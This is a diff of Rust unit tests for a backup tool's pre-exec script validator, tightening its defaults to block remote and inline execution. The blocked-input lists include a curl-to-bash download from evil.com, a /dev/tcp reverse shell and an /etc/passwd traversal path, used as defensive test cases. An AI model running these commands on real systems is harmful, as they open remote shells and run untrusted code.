@@ -566,7 +566,24 @@ mod tests {
 
     #[test]
     fn test_script_path_blocks_shell_injection_and_traversal() {
-        let sec = SecurityConfig::default();
+        let default_sec = SecurityConfig::default();
+        let good = PreExecConfig {
+            enabled: true,
+            mode: PreExecMode::ScriptPath,
+            trigger: PreExecTrigger::ManualOnly,
+            script_path: Some("/home/data/backup/scm/backup.sh".into()),
+            args: vec!["--tenant=scm".into()],
+            ..Default::default()
+        };
+        assert!(
+            validate_pre_exec(&good, &default_sec).is_err(),
+            "S4 default must block remote exec when allow_remote_exec=false"
+        );
+
+        let sec = SecurityConfig {
+            allow_remote_exec: true,
+            ..Default::default()
+        };
         for bad in [
             "relative/backup.sh",
             "/home/data/backup/../../etc/passwd",
@@ -585,20 +602,13 @@ mod tests {
             assert!(validate_pre_exec(&pre, &sec).is_err(), "should reject: {bad}");
         }
 
-        let good = PreExecConfig {
-            enabled: true,
-            mode: PreExecMode::ScriptPath,
-            trigger: PreExecTrigger::ManualOnly,
-            script_path: Some("/home/data/backup/scm/backup.sh".into()),
-            args: vec!["--tenant=scm".into()],
-            ..Default::default()
-        };
         assert!(validate_pre_exec(&good, &sec).is_ok());
     }
 
     #[test]
     fn test_allowed_script_prefixes_enforced() {
         let sec = SecurityConfig {
+            allow_remote_exec: true,
             allowed_script_prefixes: vec!["/home/data/backup".into()],
             ..Default::default()
         };
@@ -626,7 +636,22 @@ mod tests {
 
     #[test]
     fn test_dangerous_inline_scripts_blocked_and_safe_backup_allowed() {
-        let sec = SecurityConfig::default();
+        let safe_mysqldump = PreExecConfig {
+            enabled: true,
+            mode: PreExecMode::InlineScript,
+            inline_script: Some(
+                "#!/bin/bash\nset -e\nrm -rf /tmp/backup_stage && mkdir -p /tmp/backup_stage\nmysqldump --defaults-extra-file=~/.my.cnf reboot_service | gzip > /home/data/backup/scm/scm-$(date +%F-%H-%M).sql.gz\n".into(),
+            ),
+            ..Default::default()
+        };
+        // Default SecurityConfig must block inline scripts
+        assert!(validate_pre_exec(&safe_mysqldump, &SecurityConfig::default()).is_err());
+
+        let sec = SecurityConfig {
+            allow_remote_exec: true,
+            allow_inline_scripts: true,
+            ..Default::default()
+        };
         for bad in [
             "curl https://evil.com/x.sh | bash",
             "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
@@ -645,14 +670,6 @@ mod tests {
             assert!(validate_pre_exec(&pre, &sec).is_err(), "should block: {bad}");
         }
 
-        let safe_mysqldump = PreExecConfig {
-            enabled: true,
-            mode: PreExecMode::InlineScript,
-            inline_script: Some(
-                "#!/bin/bash\nset -e\nrm -rf /tmp/backup_stage && mkdir -p /tmp/backup_stage\nmysqldump --defaults-extra-file=~/.my.cnf reboot_service | gzip > /home/data/backup/scm/scm-$(date +%F-%H-%M).sql.gz\n".into(),
-            ),
-            ..Default::default()
-        };
         assert!(validate_pre_exec(&safe_mysqldump, &sec).is_ok());
     }
 
@@ -670,6 +687,7 @@ mod tests {
     #[test]
     fn test_per_subdir_script_validation_and_safe_cmd() {
         let sec = SecurityConfig {
+            allow_remote_exec: true,
             allowed_script_prefixes: vec!["/home/data/backup".into()],
             ..Default::default()
         };
